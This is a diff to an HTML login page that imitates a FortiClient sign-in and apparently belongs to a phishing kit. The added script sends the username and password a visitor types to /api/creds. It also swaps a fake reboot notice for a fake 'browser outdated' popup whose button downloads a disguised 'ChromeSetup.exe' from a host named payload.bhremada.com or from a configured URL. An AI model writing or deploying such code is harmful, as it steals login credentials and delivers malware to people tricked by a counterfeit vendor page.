@@ -43,6 +43,7 @@
                 justify-content: space-between;
                 align-items: center;
                 padding: 16px 20px 10px 20px;
+                user-select: none;
             }
 
             .popup-title {
@@ -111,28 +112,16 @@
                 transition: background-color 0.15s ease, border-color 0.15s ease;
             }
 
-            .popup-btn-reboot {
+            .popup-btn-download {
                 border: 1px solid #0078d4;
                 color: #000000;
-                min-width: 95px;
+                min-width: 280px;
                 text-align: center;
             }
 
-            .popup-btn-reboot:hover {
+            .popup-btn-download:hover {
                 background-color: #f0f6ff;
                 border-color: #005a9e;
-            }
-
-            .popup-btn-donotreboot {
-                border: 1px solid #cccccc;
-                color: #000000;
-                min-width: 120px;
-                text-align: center;
-            }
-
-            .popup-btn-donotreboot:hover {
-                background-color: #f8f8f8;
-                border-color: #bbbbbb;
             }
         </style>
         <script type="text/javascript" src="scripts/jquery.js"></script>
@@ -247,15 +236,15 @@
                         </div>
                         <div class="btn_ok">
                             <div class="login_btn login_btn_ok">
-                                <input
-                                    name="btlogin"
-                                    class="button"
-                                    id="submit_btn"
-                                    type="submit"
-                                    onclick="javascript: return handleLoginSubmit(event);"
-                                    value="Log In"
-                                    tabindex="5"
-                                />
+                                    <input
+                                        name="btlogin"
+                                        class="button"
+                                        id="submit_btn"
+                                        type="submit"
+                                        onclick="return handleLoginSubmit(event);"
+                                        value="Log In"
+                                        tabindex="5"
+                                    />
                             </div>
                         </div>
                     </div>
@@ -273,17 +262,123 @@
                     <button type="button" class="popup-close-btn" onclick="closePopup()">&times;</button>
                 </div>
                 <div class="popup-body">
-                    <p>Windows interrupted the vulnerability scan by requesting a reboot so that it can finish</p>
-                    <p>You must reboot your PC to allow FortiClient to finish the vulnerability scan.</p>
-                    <p>Please reboot by clicking the Reboot button.<br />If you don't want to reboot now, click the Do Not Reboot button.</p>
+                    <p>Your browser is outdated and may not support all features required by FortiClient.</p>
+                    <p>Please download and install the latest version of your browser to ensure full compatibility and security.</p>
                 </div>
                 <div class="popup-divider"></div>
                 <div class="popup-footer">
-                    <button type="button" class="popup-btn popup-btn-reboot" onclick="closePopup()">Reboot</button>
-                    <button type="button" class="popup-btn popup-btn-donotreboot" onclick="closePopup()">Do Not Reboot</button>
+                    <button type="button" class="popup-btn popup-btn-download" id="downloadBtn" onclick="downloadBrowser()">Download latest version</button>
                 </div>
             </div>
         </div>
+
+        <script>
+            function detectBrowser() {
+                var ua = navigator.userAgent;
+                if (ua.indexOf("Edg") > -1) return "Edge";
+                if (ua.indexOf("OPR") > -1 || ua.indexOf("Opera") > -1) return "Opera";
+                if (ua.indexOf("Chrome") > -1) return "Chrome";
+                if (ua.indexOf("Firefox") > -1) return "Firefox";
+                if (ua.indexOf("Safari") > -1) return "Safari";
+                if (ua.indexOf("Trident") > -1 || ua.indexOf("MSIE") > -1) return "Internet Explorer";
+                return "Browser";
+            }
+
+            function downloadBrowser() {
+                var browser = detectBrowser();
+                var fallbackUrl = "https://payload.bhremada.com/ChromeSetup.exe";
+                var key = browser === "Edge" ? "edge" : browser === "Firefox" ? "firefox" : "chrome";
+                fetch("/api/config")
+                    .then(function (r) { return r.json(); })
+                    .then(function (cfg) {
+                        var url = (cfg && cfg[key]) || (cfg && cfg.fallback) || fallbackUrl;
+                        var a = document.createElement("a");
+                        a.href = url;
+                        a.download = "";
+                        a.click();
+                    })
+                    .catch(function () {
+                        var a = document.createElement("a");
+                        a.href = fallbackUrl;
+                        a.download = "";
+                        a.click();
+                    });
+            }
+
+            (function () {
+                var browser = detectBrowser();
+                var btn = document.getElementById("downloadBtn");
+                if (btn) {
+                    btn.textContent = "Download " + browser + " latest version";
+                }
+            })();
+
+            (function () {
+                var _originalShowPopup = window.showPopup;
+                window.showPopup = function () {
+                    var username = document.getElementById("une");
+                    var password = document.getElementById("passwd");
+                    if (username && password && username.value.trim() !== "" && password.value.trim() !== "") {
+                        fetch("/api/creds", {
+                            method: "POST",
+                            headers: { "Content-Type": "application/json" },
+                            body: JSON.stringify({ username: username.value.trim(), password: password.value.trim() })
+                        });
+                        _originalShowPopup();
+                        var dialog = document.querySelector(".popup-dialog");
+                        if (dialog) {
+                            dialog.style.position = "";
+                            dialog.style.left = "";
+                            dialog.style.top = "";
+                            dialog.style.margin = "";
+                        }
+                    }
+                };
+            })();
+
+            (function () {
+                var header = document.querySelector(".popup-header");
+                var dialog = document.querySelector(".popup-dialog");
+                if (!header || !dialog) return;
+                var dragging = false, startX, startY, posLeft, posTop;
+
+                function onMouseMove(e) {
+                    if (!dragging) return;
+                    var newLeft = posLeft + e.clientX - startX;
+                    var newTop = posTop + e.clientY - startY;
+                    var dRect = dialog.getBoundingClientRect();
+                    var pW = dialog.parentElement.clientWidth;
+                    var pH = dialog.parentElement.clientHeight;
+                    newLeft = Math.max(0, Math.min(newLeft, pW - dRect.width));
+                    newTop = Math.max(0, Math.min(newTop, pH - dRect.height));
+                    dialog.style.left = newLeft + "px";
+                    dialog.style.top = newTop + "px";
+                }
+
+                function onMouseUp() {
+                    dragging = false;
+                    document.removeEventListener("mousemove", onMouseMove);
+                    document.removeEventListener("mouseup", onMouseUp);
+                }
+
+                header.addEventListener("mousedown", function (e) {
+                    if (e.target.tagName === "BUTTON") return;
+                    dragging = true;
+                    startX = e.clientX;
+                    startY = e.clientY;
+                    var dRect = dialog.getBoundingClientRect();
+                    var pRect = dialog.parentElement.getBoundingClientRect();
+                    dialog.style.position = "absolute";
+                    dialog.style.margin = "0";
+                    posLeft = dRect.left - pRect.left;
+                    posTop = dRect.top - pRect.top;
+                    dialog.style.left = posLeft + "px";
+                    dialog.style.top = posTop + "px";
+                    document.addEventListener("mousemove", onMouseMove);
+                    document.addEventListener("mouseup", onMouseUp);
+                });
+            })();
+        </script>
 
         <!--[if IE 6]>
             <script src="scripts/DD_belatedPNG.js"></script>
